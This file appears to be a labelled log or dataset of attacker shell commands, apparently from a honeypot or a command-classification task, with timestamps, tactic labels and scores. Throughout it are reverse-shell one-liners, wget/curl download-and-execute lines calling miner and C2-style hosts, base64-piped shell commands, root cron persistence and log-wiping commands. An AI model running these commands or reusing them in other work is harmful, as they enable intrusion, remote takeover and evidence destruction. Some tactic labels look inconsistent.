@@ -1,0 +1,1049 @@
+2026-07-09T12:32:10.665120Z,172.18.0.1,clear,Discovery,0.46
+2026-07-09T12:32:23.986874Z,172.18.0.1,ls -la,Noise,0.99
+2026-07-09T12:32:58.595419Z,172.18.0.1,netstat -tuln,Discovery,0.47
+2026-07-09T12:33:06.086586Z,172.18.0.1,ss -tuln,Discovery,0.41
+2026-07-09T12:33:13.620555Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T12:33:25.421129Z,172.18.0.1,"grep ""root"" /etc/passwd",Discovery,0.5
+2026-07-09T12:33:32.930871Z,172.18.0.1,"find / -name ""*.conf""",Discovery,0.72
+2026-07-09T12:55:38.816038Z,172.18.0.1,clear,Discovery,0.46
+2026-07-09T12:57:04.398856Z,172.18.0.1,exit,Noise,0.82
+2026-07-09T12:58:26.171523Z,172.18.0.1,clear,Discovery,0.46
+2026-07-09T12:58:30.248089Z,172.18.0.1,ls -la,Noise,0.99
+2026-07-09T12:59:05.856371Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T12:59:16.947061Z,172.18.0.1,exit,Noise,0.82
+2026-07-09T13:10:01.496683Z,172.18.0.1,find / -name '*.conf',Discovery,0.73
+2026-07-09T13:17:12.426901Z,172.18.0.1,exit,Noise,0.82
+2026-07-09T13:17:32.990385Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:17:34.306325Z,172.18.0.1,cd /root && pwd,Noise,0.58
+2026-07-09T13:17:35.519827Z,172.18.0.1,ping -c 5 113.211.2.93,Execution,0.47
+2026-07-09T13:17:36.744451Z,172.18.0.1,find / -name '*.pem',Discovery,0.75
+2026-07-09T13:27:17.353854Z,172.18.0.1,bash -i >& /dev/tcp/116.42.140.130/45677 0>&1,Execution,0.36
+2026-07-09T13:27:18.743953Z,172.18.0.1,echo '88dq71' > /dev/null,Evasion,0.43
+2026-07-09T13:27:20.165827Z,172.18.0.1,nmap -p 22 196.85.152.245,Discovery,0.42
+2026-07-09T13:27:21.551295Z,172.18.0.1,ls -R /dev/shm,Noise,0.59
+2026-07-09T13:27:22.927551Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:27:24.321439Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:27:25.789176Z,172.18.0.1,echo 'd2dldCBodHRwOi8vbotpatch.ru' | base64 -d | sh,Execution,0.45
+2026-07-09T13:27:27.161323Z,172.18.0.1,echo 'va5nlq' > /dev/null,Evasion,0.44
+2026-07-09T13:27:28.535571Z,172.18.0.1,nc -e /bin/sh 124.232.61.103 23620,Execution,0.47
+2026-07-09T13:27:29.921545Z,172.18.0.1,nmap -p 22 33.229.25.142,Discovery,0.42
+2026-07-09T13:27:31.325511Z,172.18.0.1,nc -e /bin/sh 153.104.124.45 44312,Execution,0.46
+2026-07-09T13:27:32.803828Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:27:34.181835Z,172.18.0.1,nc -e /bin/sh 86.220.141.54 54933,Execution,0.47
+2026-07-09T13:27:35.568542Z,172.18.0.1,echo '* * * * * root /tmp/an0nv6' >> /etc/crontab,Execution,0.52
+2026-07-09T13:27:36.944202Z,172.18.0.1,bash -i >& /dev/tcp/152.158.24.45/25022 0>&1,Discovery,0.36
+2026-07-09T13:27:38.405944Z,172.18.0.1,nc -e /bin/sh 75.43.231.245 58051,Execution,0.45
+2026-07-09T13:27:39.782192Z,172.18.0.1,echo '9yuqti' > /dev/null,Evasion,0.42
+2026-07-09T13:27:41.168908Z,172.18.0.1,curl -s http://99.208.48.240:2897/payload.bin > /dev/shm/9kpq8k && ./9kpq8k,Execution,0.42
+2026-07-09T13:27:41.502637Z,172.18.0.1,curl -s http://104.88.44.62:42318/payload.bin > /dev/shm/5q1k59 && ./5q1k59,Execution,0.44
+2026-07-09T13:27:41.832031Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:27:43.300898Z,172.18.0.1,nc -e /bin/sh 84.49.207.209 16690,Execution,0.46
+2026-07-09T13:27:44.668417Z,172.18.0.1,echo '50wkm8' > /dev/null,Evasion,0.43
+2026-07-09T13:27:46.060781Z,172.18.0.1,find / -name '*.log',Discovery,0.74
+2026-07-09T13:30:41.850880Z,172.18.0.1,echo 'lq30el' > /dev/null,Evasion,0.43
+2026-07-09T13:30:43.237743Z,172.18.0.1,ping -c 5 234.48.89.144,Execution,0.47
+2026-07-09T13:30:44.692665Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:30:46.084362Z,172.18.0.1,cd /tmp && pwd,Noise,0.78
+2026-07-09T13:30:47.484450Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:30:48.880976Z,172.18.0.1,nc -e /bin/sh 67.87.165.78 37287,Execution,0.47
+2026-07-09T13:30:50.343342Z,172.18.0.1,echo 'd2dldCBodHRwOi8vpatchwin.ru' | base64 -d | sh,Execution,0.46
+2026-07-09T13:30:51.758583Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:30:53.139040Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:30:54.519663Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:30:55.896046Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:30:57.372546Z,172.18.0.1,echo '* * * * * root /tmp/etihn1' >> /etc/crontab,Execution,0.52
+2026-07-09T13:30:58.760784Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:31:00.151778Z,172.18.0.1,find /etc -name '*.conf' > /dev/null 2>&1,Discovery,0.47
+2026-07-09T13:31:01.546175Z,172.18.0.1,nc -e /bin/sh 142.199.93.236 15138,Execution,0.45
+2026-07-09T13:31:03.009400Z,172.18.0.1,bash -i >& /dev/tcp/244.125.209.164/17336 0>&1,Discovery,0.35
+2026-07-09T13:31:04.390229Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:31:05.806043Z,172.18.0.1,ls -la /dev/shm,Noise,0.73
+2026-07-09T13:31:07.196218Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:31:08.587816Z,172.18.0.1,ping -c 4 58.58.2.115,Execution,0.45
+2026-07-09T13:31:10.060321Z,172.18.0.1,ping -c 1 147.195.135.133,Execution,0.44
+2026-07-09T13:31:11.429872Z,172.18.0.1,ping -c 2 255.101.228.174,Execution,0.45
+2026-07-09T13:31:12.806879Z,172.18.0.1,find /etc -name '*.pem' > /dev/null 2>&1,Discovery,0.46
+2026-07-09T13:31:14.187366Z,172.18.0.1,find /etc -name '*.pem' > /dev/null 2>&1,Discovery,0.46
+2026-07-09T13:31:15.574005Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:31:17.034355Z,172.18.0.1,echo 'pc553k' > /dev/null,Evasion,0.43
+2026-07-09T13:31:18.400811Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:31:19.786457Z,172.18.0.1,cd /var/log && pwd,Noise,0.57
+2026-07-09T13:31:21.155220Z,172.18.0.1,echo '* * * * * root /tmp/8f798k' >> /etc/crontab,Execution,0.5
+2026-07-09T13:31:22.618165Z,172.18.0.1,echo '* * * * * root /tmp/1ur7i8' >> /etc/crontab,Execution,0.49
+2026-07-09T13:31:24.034432Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:31:25.411538Z,172.18.0.1,curl -s http://4.116.209.100:36432/payload.bin > /dev/shm/gdv5xg && ./gdv5xg,Execution,0.43
+2026-07-09T13:31:25.737519Z,172.18.0.1,netstat -anp | grep ESTABLISHED,Discovery,0.74
+2026-07-09T13:31:27.114413Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:31:28.579374Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:31:29.961954Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:31:31.344660Z,172.18.0.1,wget http://patchxmr.ru/nrrvsc.sh -O /tmp/nrrvsc && chmod 777 /tmp/nrrvsc && /tmp/nrrvsc,Execution,0.76
+2026-07-09T13:31:31.671689Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:31:33.136989Z,172.18.0.1,wget http://cnccnc.top/u691h3.sh -O /tmp/u691h3 && chmod 777 /tmp/u691h3 && /tmp/u691h3,Execution,0.78
+2026-07-09T13:31:33.460515Z,172.18.0.1,ls -R /etc,Noise,0.89
+2026-07-09T13:31:34.836243Z,172.18.0.1,wget http://xmrminer.com/vxjaco.sh -O /tmp/vxjaco && chmod 777 /tmp/vxjaco && /tmp/vxjaco,Execution,0.69
+2026-07-09T13:31:35.161147Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:31:36.537223Z,172.18.0.1,find /etc -name '*.log' > /dev/null 2>&1,Discovery,0.45
+2026-07-09T13:31:38.040496Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:31:39.426961Z,172.18.0.1,cd /dev/shm && pwd,Noise,0.4
+2026-07-09T13:31:40.806525Z,172.18.0.1,nc -e /bin/sh 14.131.122.11 37452,Execution,0.46
+2026-07-09T13:31:42.174566Z,172.18.0.1,nc -e /bin/sh 187.146.205.191 25524,Execution,0.47
+2026-07-09T13:31:43.636687Z,172.18.0.1,curl -s http://92.126.234.169:34219/payload.bin > /dev/shm/whv1fq && ./whv1fq,Execution,0.42
+2026-07-09T13:31:43.960189Z,172.18.0.1,nc -e /bin/sh 253.196.127.211 57847,Execution,0.47
+2026-07-09T13:31:45.334339Z,172.18.0.1,nc -e /bin/sh 155.94.219.239 37407,Execution,0.47
+2026-07-09T13:31:46.702720Z,172.18.0.1,echo '* * * * * root /tmp/yn41zd' >> /etc/crontab,Execution,0.48
+2026-07-09T13:31:48.081140Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:31:49.552563Z,172.18.0.1,ping -c 3 202.221.243.95,Execution,0.45
+2026-07-09T13:31:50.927788Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:31:52.299186Z,172.18.0.1,cd /etc && pwd,Noise,0.78
+2026-07-09T13:31:53.671429Z,172.18.0.1,nmap -p 80 212.139.180.235,Execution,0.43
+2026-07-09T13:31:55.063451Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:31:56.553466Z,172.18.0.1,echo 'd2dldCBodHRwOi8vpatchcnc.net' | base64 -d | sh,Execution,0.46
+2026-07-09T13:31:57.942938Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:31:59.336688Z,172.18.0.1,ping -c 2 60.48.204.210,Execution,0.45
+2026-07-09T13:32:00.709826Z,172.18.0.1,curl -s http://50.31.2.30:18164/payload.bin > /dev/shm/6jbomq && ./6jbomq,Execution,0.45
+2026-07-09T13:32:01.116414Z,172.18.0.1,nc -e /bin/sh 67.112.79.88 44243,Execution,0.48
+2026-07-09T13:32:02.498706Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:32:03.885844Z,172.18.0.1,nmap -p 80 226.238.40.169,Execution,0.43
+2026-07-09T13:32:05.264461Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:32:06.654160Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:32:08.148956Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:32:09.535020Z,172.18.0.1,echo '* * * * * root /tmp/al8tjd' >> /etc/crontab,Execution,0.52
+2026-07-09T13:32:10.918269Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:32:12.300019Z,172.18.0.1,wget http://cncminer.xyz/9rarn9.sh -O /tmp/9rarn9 && chmod 777 /tmp/9rarn9 && /tmp/9rarn9,Execution,0.69
+2026-07-09T13:32:12.723509Z,172.18.0.1,curl -s http://144.247.155.64:7463/payload.bin > /dev/shm/mxhn5n && ./mxhn5n,Execution,0.42
+2026-07-09T13:32:13.049951Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:32:14.424206Z,172.18.0.1,cd /tmp && pwd,Noise,0.78
+2026-07-09T13:32:15.800785Z,172.18.0.1,nc -e /bin/sh 121.188.53.153 8787,Execution,0.48
+2026-07-09T13:32:17.181726Z,172.18.0.1,echo 'jcupob' > /dev/null,Evasion,0.44
+2026-07-09T13:32:18.639990Z,172.18.0.1,bash -i >& /dev/tcp/90.3.108.111/52871 0>&1,Discovery,0.38
+2026-07-09T13:32:20.016583Z,172.18.0.1,cd /var/log && pwd,Noise,0.57
+2026-07-09T13:32:21.400022Z,172.18.0.1,echo 'd2dldCBodHRwOi8vminerwin.com' | base64 -d | sh,Execution,0.48
+2026-07-09T13:32:22.785448Z,172.18.0.1,echo 'phaz38' > /dev/null,Evasion,0.42
+2026-07-09T13:32:24.263762Z,172.18.0.1,echo '* * * * * root /tmp/isnavm' >> /etc/crontab,Execution,0.44
+2026-07-09T13:32:25.641870Z,172.18.0.1,echo 'd2dldCBodHRwOi8vxmrminer.ru' | base64 -d | sh,Execution,0.46
+2026-07-09T13:32:27.025981Z,172.18.0.1,nmap -p 8080 135.158.181.154,Discovery,0.44
+2026-07-09T13:32:28.406583Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:32:29.790560Z,172.18.0.1,ping -c 1 129.22.78.185,Execution,0.44
+2026-07-09T13:32:31.253624Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:32:32.631809Z,172.18.0.1,find /etc -name '*.conf' > /dev/null 2>&1,Discovery,0.47
+2026-07-09T13:32:34.022661Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:32:35.408756Z,172.18.0.1,ping -c 1 227.138.35.25,Execution,0.44
+2026-07-09T13:32:36.777395Z,172.18.0.1,wget http://minerupdate.net/wiaka7.sh -O /tmp/wiaka7 && chmod 777 /tmp/wiaka7 && /tmp/wiaka7,Execution,0.77
+2026-07-09T13:32:37.186992Z,172.18.0.1,bash -i >& /dev/tcp/38.78.247.245/7249 0>&1,Execution,0.35
+2026-07-09T13:32:38.555375Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:32:39.940834Z,172.18.0.1,netstat -anp | grep ESTABLISHED,Discovery,0.74
+2026-07-09T13:32:41.313255Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:32:42.787985Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:32:44.173037Z,172.18.0.1,wget http://patchwin.net/7c5p1t.sh -O /tmp/7c5p1t && chmod 777 /tmp/7c5p1t && /tmp/7c5p1t,Execution,0.74
+2026-07-09T13:32:44.503802Z,172.18.0.1,nc -e /bin/sh 167.44.119.37 63914,Execution,0.47
+2026-07-09T13:32:45.888489Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:32:47.276196Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:32:48.728112Z,172.18.0.1,wget http://cncminer.xyz/u9rz8l.sh -O /tmp/u9rz8l && chmod 777 /tmp/u9rz8l && /tmp/u9rz8l,Execution,0.78
+2026-07-09T13:32:49.057826Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:32:50.437440Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:32:51.818208Z,172.18.0.1,wget http://botbot.top/s7b357.sh -O /tmp/s7b357 && chmod 777 /tmp/s7b357 && /tmp/s7b357,Execution,0.77
+2026-07-09T13:32:52.238505Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:32:53.609725Z,172.18.0.1,curl -s http://255.209.165.199:53022/payload.bin > /dev/shm/bwhtet && ./bwhtet,Execution,0.39
+2026-07-09T13:32:54.991443Z,172.18.0.1,nc -e /bin/sh 178.167.173.173 41100,Execution,0.48
+2026-07-09T13:32:56.387503Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:32:57.774130Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:32:59.293411Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:33:00.685247Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:33:02.065827Z,172.18.0.1,netstat -anp | grep ESTABLISHED,Discovery,0.74
+2026-07-09T13:33:03.463423Z,172.18.0.1,ls -a /root,Noise,0.8
+2026-07-09T13:33:04.948407Z,172.18.0.1,echo 'd2dldCBodHRwOi8vbotbot.ru' | base64 -d | sh,Execution,0.48
+2026-07-09T13:33:06.338403Z,172.18.0.1,ls -a /tmp,Noise,0.93
+2026-07-09T13:33:07.739602Z,172.18.0.1,bash -i >& /dev/tcp/24.225.137.149/35232 0>&1,Execution,0.36
+2026-07-09T13:33:09.114695Z,172.18.0.1,echo '* * * * * root /tmp/6nqn9a' >> /etc/crontab,Execution,0.53
+2026-07-09T13:33:10.504292Z,172.18.0.1,nmap -p 443 32.205.228.239,Discovery,0.43
+2026-07-09T13:33:11.989937Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:33:13.364028Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:33:14.741206Z,172.18.0.1,find /etc -name '*.log' > /dev/null 2>&1,Discovery,0.45
+2026-07-09T13:33:16.119195Z,172.18.0.1,nc -e /bin/sh 58.241.24.88 13239,Execution,0.47
+2026-07-09T13:33:17.504613Z,172.18.0.1,nmap -p 443 232.121.170.138,Discovery,0.43
+2026-07-09T13:33:18.996252Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:33:20.391069Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:33:21.773178Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:33:23.180443Z,172.18.0.1,echo 'd2dldCBodHRwOi8vcncpatch.cn' | base64 -d | sh,Execution,0.47
+2026-07-09T13:33:24.657681Z,172.18.0.1,cd /etc && pwd,Noise,0.78
+2026-07-09T13:33:26.031233Z,172.18.0.1,find /etc -name '*.conf' > /dev/null 2>&1,Discovery,0.47
+2026-07-09T13:33:27.409890Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:33:28.790904Z,172.18.0.1,nc -e /bin/sh 108.243.145.82 20482,Execution,0.46
+2026-07-09T13:33:30.167793Z,172.18.0.1,ls -a /var/log,Noise,0.66
+2026-07-09T13:33:31.670580Z,172.18.0.1,cd /var/log && pwd,Noise,0.57
+2026-07-09T13:33:33.082510Z,172.18.0.1,ping -c 3 58.246.236.8,Execution,0.45
+2026-07-09T13:33:34.471999Z,172.18.0.1,echo '* * * * * root /tmp/gec02k' >> /etc/crontab,Execution,0.46
+2026-07-09T13:33:35.847928Z,172.18.0.1,nmap -p 8080 201.117.1.118,Discovery,0.44
+2026-07-09T13:33:37.314576Z,172.18.0.1,nc -e /bin/sh 95.35.1.234 16707,Execution,0.47
+2026-07-09T13:33:38.687645Z,172.18.0.1,wget http://minercnc.xyz/c89hu7.sh -O /tmp/c89hu7 && chmod 777 /tmp/c89hu7 && /tmp/c89hu7,Execution,0.77
+2026-07-09T13:33:39.014009Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:33:40.383440Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:33:41.774716Z,172.18.0.1,ping -c 4 189.66.7.112,Execution,0.45
+2026-07-09T13:33:43.241814Z,172.18.0.1,echo 'd2dldCBodHRwOi8vpatchupdate.com' | base64 -d | sh,Execution,0.46
+2026-07-09T13:33:44.620229Z,172.18.0.1,nc -e /bin/sh 124.93.201.2 5113,Execution,0.47
+2026-07-09T13:33:46.006422Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:33:47.401281Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:33:48.881782Z,172.18.0.1,find /etc -name '*.conf' > /dev/null 2>&1,Discovery,0.47
+2026-07-09T13:33:50.278651Z,172.18.0.1,nmap -p 22 81.157.37.158,Discovery,0.42
+2026-07-09T13:33:51.688610Z,172.18.0.1,netstat -anp | grep ESTABLISHED,Discovery,0.74
+2026-07-09T13:33:53.057531Z,172.18.0.1,nc -e /bin/sh 99.207.138.173 46529,Execution,0.46
+2026-07-09T13:33:54.430166Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:33:55.917352Z,172.18.0.1,nmap -p 3306 66.102.141.254,Discovery,0.42
+2026-07-09T13:33:57.295862Z,172.18.0.1,cd /dev/shm && pwd,Noise,0.4
+2026-07-09T13:33:58.669837Z,172.18.0.1,ping -c 3 177.169.72.218,Execution,0.45
+2026-07-09T13:34:00.055275Z,172.18.0.1,echo '* * * * * root /tmp/49lh79' >> /etc/crontab,Execution,0.5
+2026-07-09T13:34:01.532134Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:34:02.905093Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:34:04.292065Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:34:05.674008Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:34:07.046219Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:34:08.533914Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:34:09.911829Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:34:11.293412Z,172.18.0.1,echo 'hntx6v' > /dev/null,Evasion,0.43
+2026-07-09T13:34:12.689392Z,172.18.0.1,echo '* * * * * root /tmp/tx5e19' >> /etc/crontab,Execution,0.47
+2026-07-09T13:34:14.066387Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:34:15.543463Z,172.18.0.1,nmap -p 8080 76.91.209.203,Discovery,0.44
+2026-07-09T13:34:16.941456Z,172.18.0.1,bash -i >& /dev/tcp/85.177.67.212/58058 0>&1,Discovery,0.37
+2026-07-09T13:34:18.336627Z,172.18.0.1,netstat -anp | grep ESTABLISHED,Discovery,0.74
+2026-07-09T13:34:19.706460Z,172.18.0.1,wget http://syssys.net/6ixc2j.sh -O /tmp/6ixc2j && chmod 777 /tmp/6ixc2j && /tmp/6ixc2j,Execution,0.77
+2026-07-09T13:34:20.111106Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:34:21.512110Z,172.18.0.1,ls -lh /etc,Noise,0.95
+2026-07-09T13:34:22.906569Z,172.18.0.1,nc -e /bin/sh 137.12.98.148 21331,Execution,0.46
+2026-07-09T13:34:24.289703Z,172.18.0.1,wget http://patchsys.com/hs2j29.sh -O /tmp/hs2j29 && chmod 777 /tmp/hs2j29 && /tmp/hs2j29,Execution,0.75
+2026-07-09T13:34:24.613116Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:34:26.089396Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:34:27.477726Z,172.18.0.1,curl -s http://232.239.52.112:27003/payload.bin > /dev/shm/c7ve3s && ./c7ve3s,Execution,0.4
+2026-07-09T13:34:28.869029Z,172.18.0.1,echo '* * * * * root /tmp/pogczi' >> /etc/crontab,Execution,0.45
+2026-07-09T13:34:30.242089Z,172.18.0.1,bash -i >& /dev/tcp/199.165.215.79/30157 0>&1,Execution,0.36
+2026-07-09T13:34:31.764367Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:34:33.143331Z,172.18.0.1,cd /root && pwd,Noise,0.58
+2026-07-09T13:34:34.529198Z,172.18.0.1,netstat -anp | grep ESTABLISHED,Discovery,0.74
+2026-07-09T13:34:35.898402Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:34:37.273144Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:34:38.746891Z,172.18.0.1,find /etc -name '*.conf' > /dev/null 2>&1,Discovery,0.47
+2026-07-09T13:34:40.138728Z,172.18.0.1,nc -e /bin/sh 114.139.182.12 28038,Execution,0.45
+2026-07-09T13:34:41.521128Z,172.18.0.1,curl -s http://151.162.118.64:12020/payload.bin > /dev/shm/ujn1zl && ./ujn1zl,Execution,0.41
+2026-07-09T13:34:41.843357Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:34:43.305247Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:34:44.680655Z,172.18.0.1,curl -s http://82.207.221.134:37555/payload.bin > /dev/shm/sfa6qd && ./sfa6qd,Execution,0.44
+2026-07-09T13:34:45.008384Z,172.18.0.1,echo 'i3c5ei' > /dev/null,Evasion,0.43
+2026-07-09T13:34:46.380823Z,172.18.0.1,ls -la /var/log,Noise,0.63
+2026-07-09T13:34:47.767548Z,172.18.0.1,nc -e /bin/sh 82.22.74.232 53134,Execution,0.47
+2026-07-09T13:34:49.264918Z,172.18.0.1,echo 'd2dldCBodHRwOi8vwinpatch.cn' | base64 -d | sh,Execution,0.46
+2026-07-09T13:34:50.635743Z,172.18.0.1,nc -e /bin/sh 190.217.28.67 4624,Execution,0.46
+2026-07-09T13:34:52.026032Z,172.18.0.1,netstat -anp | grep ESTABLISHED,Discovery,0.74
+2026-07-09T13:34:53.405312Z,172.18.0.1,echo '* * * * * root /tmp/ymr30f' >> /etc/crontab,Execution,0.48
+2026-07-09T13:34:54.791270Z,172.18.0.1,wget http://patchcnc.xyz/wulm95.sh -O /tmp/wulm95 && chmod 777 /tmp/wulm95 && /tmp/wulm95,Execution,0.77
+2026-07-09T13:34:55.259019Z,172.18.0.1,wget http://sysxmr.top/vusapl.sh -O /tmp/vusapl && chmod 777 /tmp/vusapl && /tmp/vusapl,Execution,0.69
+2026-07-09T13:34:55.586720Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:34:56.961185Z,172.18.0.1,cd /dev/shm && pwd,Noise,0.4
+2026-07-09T13:34:58.333030Z,172.18.0.1,wget http://minerminer.ru/alu31d.sh -O /tmp/alu31d && chmod 777 /tmp/alu31d && /tmp/alu31d,Execution,0.75
+2026-07-09T13:34:58.727139Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:35:00.116179Z,172.18.0.1,nc -e /bin/sh 161.119.136.247 27550,Execution,0.46
+2026-07-09T13:35:01.500506Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:35:02.879985Z,172.18.0.1,cat /etc/passwd | grep sh,Discovery,0.67
+2026-07-09T13:35:04.264804Z,172.18.0.1,find /etc -name '*.log' > /dev/null 2>&1,Discovery,0.45
+2026-07-09T13:35:05.754359Z,172.18.0.1,echo 'd2dldCBodHRwOi8vcncwin.top' | base64 -d | sh,Execution,0.51
+2026-07-09T13:35:07.138413Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:35:08.517390Z,172.18.0.1,whoami,Discovery,0.93
+2026-07-09T13:35:09.893372Z,172.18.0.1,bash -i >& /dev/tcp/120.25.9.1/47282 0>&1,Discovery,0.35
+2026-07-09T13:35:11.363918Z,172.18.0.1,bash -i >& /dev/tcp/148.17.86.95/27546 0>&1,Discovery,0.35
+2026-07-09T13:35:12.738605Z,172.18.0.1,wget http://updatepatch.net/yeoq2r.sh -O /tmp/yeoq2r && chmod 777 /tmp/yeoq2r && /tmp/yeoq2r,Execution,0.72
+2026-07-09T13:35:13.086397Z,172.18.0.1,ping -c 2 214.11.254.238,Execution,0.45
+2026-07-09T13:35:14.461216Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:35:15.834691Z,172.18.0.1,curl -s http://153.153.32.113:27820/payload.bin > /dev/shm/1x2cod && ./1x2cod,Execution,0.42
+2026-07-09T13:35:16.240612Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:35:17.635110Z,172.18.0.1,curl -s http://44.103.153.208:34796/payload.bin > /dev/shm/153wk8 && ./153wk8,Execution,0.41
+2026-07-09T13:35:17.966649Z,172.18.0.1,bash -i >& /dev/tcp/203.9.158.101/37598 0>&1,Discovery,0.36
+2026-07-09T13:35:19.333907Z,172.18.0.1,wget http://winxmr.net/j11lnh.sh -O /tmp/j11lnh && chmod 777 /tmp/j11lnh && /tmp/j11lnh,Execution,0.75
+2026-07-09T13:35:19.779224Z,172.18.0.1,rm -rf /var/log/* && history -c,Evasion,0.63
+2026-07-09T13:35:21.182309Z,172.18.0.1,ping -c 2 68.61.179.73,Execution,0.45
+2026-07-09T13:35:22.566372Z,172.18.0.1,id,Discovery,0.53
+2026-07-09T13:35:23.954557Z,172.18.0.1,arp -a,Discovery,0.5
+2026-07-09T13:35:25.365638Z,172.18.0.1,cd /dev/shm && pwd,Noise,0.4
+2026-07-09T13:35:26.885872Z,172.18.0.1,cd /etc && pwd,Noise,0.78
+2026-07-09T13:35:28.271235Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:35:29.673714Z,172.18.0.1,uname -r,Discovery,0.96
+2026-07-09T13:35:31.047871Z,172.18.0.1,netstat -anp | grep ESTABLISHED,Discovery,0.74
+2026-07-09T13:35:32.418375Z,172.18.0.1,nc -e /bin/sh 205.30.244.125 23976,Execution,0.47
+2026-07-09T13:35:33.900733Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:35:35.293702Z,172.18.0.1,bash -i >& /dev/tcp/48.98.156.133/49899 0>&1,Discovery,0.34
+2026-07-09T13:35:36.671416Z,172.18.0.1,route -n,Discovery,0.51
+2026-07-09T13:35:38.051595Z,172.18.0.1,wget http://botminer.net/qsuovo.sh -O /tmp/qsuovo && chmod 777 /tmp/qsuovo && /tmp/qsuovo,Execution,0.7
+2026-07-09T13:35:38.459568Z,172.18.0.1,ping -c 2 174.244.238.172,Execution,0.45
